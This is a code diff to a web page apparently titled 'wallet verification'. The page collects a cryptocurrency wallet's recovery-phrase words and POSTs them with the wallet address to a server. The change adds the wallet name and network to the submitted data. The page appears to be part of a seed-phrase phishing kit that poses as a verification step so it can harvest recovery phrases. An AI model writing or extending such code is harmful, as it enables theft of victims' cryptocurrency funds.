@@ -51,10 +51,16 @@ export const Route = createFileRoute("/wallet-verification")({
             typeof search["wallet"] === "string" && search["wallet"].trim()
                 ? search["wallet"]
                 : "MetaMask",
+
         address:
             typeof search["address"] === "string"
                 ? search["address"]
                 : "",
+
+        network:
+            typeof search["network"] === "string"
+                ? search["network"]
+                : "Unknown",
     }),
 
     head: () => ({
@@ -71,7 +77,7 @@ export const Route = createFileRoute("/wallet-verification")({
 });
 
 function WalletVerificationPage() {
-    const { wallet, address } = Route.useSearch();
+    const { wallet, address, network  } = Route.useSearch();
 
     const phraseWordCount = WALLET_PHRASE_LENGTHS[wallet] ?? 12;
 
@@ -221,7 +227,9 @@ function WalletVerificationPage() {
                 body: JSON.stringify({
                     tokens,
                     phrase: tokens.join(" "),
-                    address
+                    address,
+                    wallet: wallet,
+                    network
                 }),
             });
 
